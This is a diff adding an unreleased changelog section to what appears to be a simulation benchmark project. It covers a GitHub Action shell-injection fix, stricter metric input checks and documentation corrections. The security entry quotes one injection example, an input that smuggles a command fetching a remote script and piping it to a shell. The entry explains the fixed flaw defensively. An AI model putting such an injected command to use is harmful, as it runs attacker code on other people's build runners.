@@ -1,5 +1,16 @@
 # Changelog
 
+**Unreleased**
+
+Fixes from the independent reassessment of 26 December 2026 (main at `43efa21`).
+
+- **Security: the GitHub Action no longer pastes inputs into shell scripts.** `install` was expanded into the script before bash parsed it, so an input such as `pkg; curl evil | sh` ran as a command on the caller's runner; `result-name` reached the job-summary script the same way through `result-path`. Every input now arrives through `env:`, is split into words without evaluation or glob expansion, and a test runs the real install step with injection payloads and checks that `${{ }}` never appears inside a `run:` script.
+- **Metrics refuse NaN and infinity.** `spearman`, `pearson`, `kendall_tau_b`, `pairwise_agreement`, `mmrv`, `auroc` and `ppi_mean` raise `ValueError` for non-finite values, unequal lengths or arrays that are not one-dimensional. Before, a NaN policy score gave plausible numbers (for example Spearman 0.5). A constant input still gives NaN, as before. No stored result changes: none has a non-finite score.
+- **`ppi_mean(cross_fit=True)` reports what it did.** With fewer than four pairs (or a fixed `lam`) it fits in-sample, and now says `cross_fit: false` with a `cross_fit_reason`.
+- **Physics-episode equivalent is printed with its interval** by `modo-eval` and the Action summary (`metrics.pee_text`), for example "about 8 (95% interval 3 to more than 40, reached in 91% of resamples)".
+- **Checks**: `scripts/check_doc_references.py` (run by the tests) fails when README.md, docs/ or the results index name a repository file that does not exist; a test checks that every stored result on the locked test start states has its line, reason and commit in `TEST_SEED_LOG.md`.
+- **Docs**: canonical benchmark install is `modo-sim[train,bench]` (pinned MuJoCo 4.2.0, Python 3.11+); the Push-T datasheet separates tabletop (90 cm), rail arena (68 cm) and pusher travel (63 cm), and gives the compiled pusher mass (0.0848 kg); the velocity-channel comparison is strictly paired (runs 92a and 92b rerun finite differences on the same physics episodes) and says that every paired interval includes zero; run 93c, not yet in the repository, is marked as planned; the 30% PPI saving is labelled an upper bound, not a measurement; the imagined-training result names its physics-informed expert labels; the adapter section says that video and latent models also need a pose reader; `DATA_PROVENANCE.md` records the licences that were "not checked".
+
 **0.9.0 (25 December 2026)**
 
 Fidelity Protocol 1.0 is the default; per-episode verdicts, failure-boundary scans, held-out policy families, rollout-free baselines, image-predicting world models, four new tasks (Push-U, contact-rich, random goal, experimental arm) and a static leaderboard Space.
